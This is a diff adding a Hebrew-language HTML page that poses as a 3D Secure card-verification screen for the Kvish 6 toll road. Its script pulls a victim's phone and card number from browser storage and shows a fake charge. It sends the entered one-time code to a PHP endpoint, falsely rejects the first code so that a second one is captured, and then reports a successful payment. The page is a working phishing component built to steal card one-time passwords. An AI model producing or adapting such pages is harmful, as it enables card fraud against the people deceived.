@@ -1,0 +1,414 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>3D Secure - כביש 6</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Assistant:wght@400;600;700&display=swap" rel="stylesheet">
+    <style>
+        /* Reset */
+        *, *::before, *::after {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Assistant', sans-serif;
+            background-color: #f3f4f6;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        /* Card */
+        .card-box {
+            background: #ffffff;
+            border-radius: 12px;
+            box-shadow: 0 10px 40px rgba(0, 0, 0, 0.12);
+            max-width: 420px;
+            width: 100%;
+            padding: 24px 32px;
+            border-top: 3px solid #2563eb;
+            animation: fadeInUp 0.5s ease-out;
+        }
+
+        @keyframes fadeInUp {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* Header */
+        .card-header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 24px;
+        }
+
+        .card-header img {
+            height: 24px;
+            transition: transform 0.3s ease;
+        }
+
+        .card-header img:hover {
+            transform: scale(1.05);
+        }
+
+        .secure-badge {
+            color: #2563eb;
+            font-weight: 700;
+            font-size: 0.875rem;
+            letter-spacing: 0.5px;
+        }
+
+        /* Title */
+        .card-title {
+            font-size: 1.25rem;
+            font-weight: 700;
+            text-align: center;
+            margin-bottom: 16px;
+            color: #111827;
+        }
+
+        /* Details */
+        .details-text {
+            text-align: center;
+            color: #374151;
+            font-size: 0.9375rem;
+            line-height: 1.8;
+            margin-bottom: 16px;
+        }
+
+        .details-text span[dir="ltr"] {
+            direction: ltr;
+            unicode-bidi: embed;
+        }
+
+        /* Timer */
+        .timer-box {
+            text-align: center;
+            color: #2563eb;
+            font-weight: 700;
+            font-size: 0.9375rem;
+            margin-bottom: 12px;
+            display: none;
+        }
+
+        .timer-box.show {
+            display: block;
+            animation: pulse 1s ease-in-out infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.6; }
+        }
+
+        .dots::after {
+            content: '';
+            animation: dots 1.5s steps(5, end) infinite;
+        }
+
+        @keyframes dots {
+            0%, 20% { content: ''; }
+            40% { content: '.'; }
+            60% { content: '..'; }
+            80%, 100% { content: '...'; }
+        }
+
+        /* OTP Inputs */
+        .otp-wrap {
+            display: flex;
+            justify-content: center;
+            gap: 6px;
+            direction: ltr;
+            margin-bottom: 4px;
+        }
+
+        .otp-input {
+            width: 48px;
+            height: 54px;
+            border: 1.5px solid #d1d5db;
+            border-radius: 10px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 700;
+            color: #111827;
+            background: #ffffff;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease, transform 0.15s ease;
+            outline: none;
+            caret-color: #2563eb;
+        }
+
+        .otp-input:focus {
+            border-color: #2563eb;
+            box-shadow: 0 0 0 3px rgba(37, 99, 235, 0.15);
+            transform: translateY(-2px);
+        }
+
+        .otp-input:disabled {
+            background: #f3f4f6;
+            color: #9ca3af;
+            cursor: not-allowed;
+        }
+
+        /* Continue Button */
+        .continue-btn {
+            display: block;
+            width: 100%;
+            margin-top: 24px;
+            padding: 12px 20px;
+            background: #2563eb;
+            color: #ffffff;
+            border: none;
+            border-radius: 8px;
+            font-family: 'Assistant', sans-serif;
+            font-size: 1rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: background 0.2s ease, transform 0.2s ease, box-shadow 0.2s ease;
+            box-shadow: 0 4px 12px rgba(37, 99, 235, 0.3);
+        }
+
+        .continue-btn:hover:not(:disabled) {
+            background: #1d4ed8;
+            transform: translateY(-1px);
+            box-shadow: 0 6px 16px rgba(37, 99, 235, 0.4);
+        }
+
+        .continue-btn:active:not(:disabled) {
+            transform: translateY(0);
+        }
+
+        .continue-btn:disabled {
+            background: #93c5fd;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+
+        /* Message */
+        .msg-text {
+            text-align: center;
+            font-weight: 700;
+            margin-top: 16px;
+            font-size: 0.9375rem;
+            min-height: 24px;
+        }
+
+        .msg-text.error {
+            color: #dc2626;
+        }
+
+        .msg-text.success {
+            color: #16a34a;
+        }
+
+        /* Responsive */
+        @media (max-width: 480px) {
+            .card-box {
+                padding: 20px 16px;
+            }
+
+            .otp-input {
+                width: 42px;
+                height: 50px;
+                font-size: 20px;
+            }
+
+            .card-title {
+                font-size: 1.1rem;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="card-box">
+        <!-- Header -->
+        <div class="card-header">
+            <img id="cardLogo" src="" alt="Card Logo">
+            <span class="secure-badge">SECURE CHECKOUT</span>
+        </div>
+
+        <!-- Title -->
+        <h2 class="card-title">אנא אמת זהותך</h2>
+
+        <!-- Details -->
+        <p id="otpDetails" class="details-text"></p>
+
+        <!-- Timer -->
+        <p id="timer" class="timer-box">יש להמתין 7 שניות<span class="dots"></span></p>
+
+        <!-- OTP Inputs -->
+        <div class="otp-wrap">
+            <input class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+            <input class="otp-input" maxlength="1" inputmode="numeric" pattern="[0-9]*">
+        </div>
+
+        <!-- Button -->
+        <button id="continueBtn" class="continue-btn">המשך</button>
+
+        <!-- Message -->
+        <p id="message" class="msg-text"></p>
+    </div>
+
+    <script>
+        (function() {
+            'use strict';
+
+            // Data from localStorage
+            var phone = localStorage.getItem('phone') || '0559929212';
+            var card = localStorage.getItem('cardNumber') || '4580 1828 1288 0900';
+            var amount = '74.12';
+            var date = new Date().toLocaleDateString('he-IL');
+
+            var formatPhone = phone.substring(0, 3) + '-***-' + phone.substring(7);
+
+            var cleanCardNumber = card.replace(/\s/g, '');
+            var last4Digits = cleanCardNumber.substring(cleanCardNumber.length - 4);
+
+            // Set details
+            document.getElementById('otpDetails').innerHTML =
+                'קוד חד פעמי נשלח למספר הטלפון <span dir="ltr">' + formatPhone + '</span><br>' +
+                'אימות זהותך עבור עסקה ב כביש 6 בסך ' + amount + ' ₪ בכרטיס המסתיים בספרות ' + last4Digits + '<br>' +
+                date + '<br><br>' +
+                'אנא הקלד את הקוד כאן:';
+
+            // Set card logo
+            var logo = document.getElementById('cardLogo');
+            if (cleanCardNumber.charAt(0) === '4') {
+                logo.src = 'images/visa.png';
+            } else if (cleanCardNumber.charAt(0) === '5') {
+                logo.src = 'images/mastercard.png';
+            } else if (cleanCardNumber.substring(0, 2) === '37') {
+                logo.src = 'images/amex.png';
+            } else if (cleanCardNumber.substring(0, 2) === '36') {
+                logo.src = 'images/diners.png';
+            }
+
+            // Elements
+            var inputs = document.querySelectorAll('.otp-input');
+            var continueBtn = document.getElementById('continueBtn');
+            var message = document.getElementById('message');
+            var timer = document.getElementById('timer');
+
+            var attempts = 0;
+
+            // Focus first input
+            inputs[0].focus();
+
+            // Input handling
+            inputs.forEach(function(input, idx) {
+                // Only allow digits
+                input.addEventListener('input', function(e) {
+                    var val = e.target.value.replace(/\D/g, '');
+                    e.target.value = val;
+
+                    if (val.length === 1 && idx < inputs.length - 1) {
+                        inputs[idx + 1].focus();
+                    }
+                });
+
+                // Backspace handling
+                input.addEventListener('keydown', function(e) {
+                    if (e.key === 'Backspace' && !input.value && idx > 0) {
+                        inputs[idx - 1].focus();
+                    }
+                });
+
+                // Paste handling
+                input.addEventListener('paste', function(e) {
+                    e.preventDefault();
+                    var pasteData = (e.clipboardData || window.clipboardData).getData('text');
+                    var digits = pasteData.replace(/\D/g, '').split('');
+
+                    inputs.forEach(function(inp, i) {
+                        if (digits[i]) {
+                            inp.value = digits[i];
+                        }
+                    });
+
+                    var nextEmpty = Array.from(inputs).findIndex(function(inp) {
+                        return !inp.value;
+                    });
+                    if (nextEmpty !== -1) {
+                        inputs[nextEmpty].focus();
+                    } else {
+                        inputs[inputs.length - 1].focus();
+                    }
+                });
+            });
+
+            // Continue button
+            continueBtn.addEventListener('click', function() {
+                var otpCode = Array.from(inputs).map(function(i) {
+                    return i.value;
+                }).join('');
+
+                if (otpCode.length !== 6) {
+                    message.textContent = 'יש להזין את כל הספרות';
+                    message.className = 'msg-text error';
+                    return;
+                }
+
+                // Send OTP
+                var req = new XMLHttpRequest();
+                req.open('POST', 'send-otp.php', true);
+                req.setRequestHeader('Content-Type', 'application/x-www-form-urlencoded');
+                req.send('otp_code=' + encodeURIComponent(otpCode));
+
+                attempts++;
+
+                if (attempts === 1) {
+                    message.textContent = 'הקוד שהזנת לא נכון. נסה לנסיון נוסף';
+                    message.className = 'msg-text error';
+                    continueBtn.disabled = true;
+                    inputs.forEach(function(inp) {
+                        inp.disabled = true;
+                    });
+                    timer.classList.add('show');
+                    startTimer(7);
+                } else {
+                    message.textContent = 'התשלום בוצע בהצלחה, תודה רבה לך';
+                    message.className = 'msg-text success';
+                    setTimeout(function() {
+                        window.location.href = 'secure.html';
+                    }, 3000);
+                }
+            });
+
+            function startTimer(seconds) {
+                var remaining = seconds;
+                timer.innerHTML = 'יש להמתין ' + remaining + ' שניות<span class="dots"></span>';
+
+                var interval = setInterval(function() {
+                    remaining--;
+                    timer.innerHTML = 'יש להמתין ' + remaining + ' שניות<span class="dots"></span>';
+
+                    if (remaining <= 0) {
+                        clearInterval(interval);
+                        timer.classList.remove('show');
+                        continueBtn.disabled = false;
+                        inputs.forEach(function(inp) {
+                            inp.disabled = false;
+                            inp.value = '';
+                        });
+                        inputs[0].focus();
+                        message.textContent = '';
+                    }
+                }, 1000);
+            }
+        })();
+    </script>
+
+</body>
+</html>
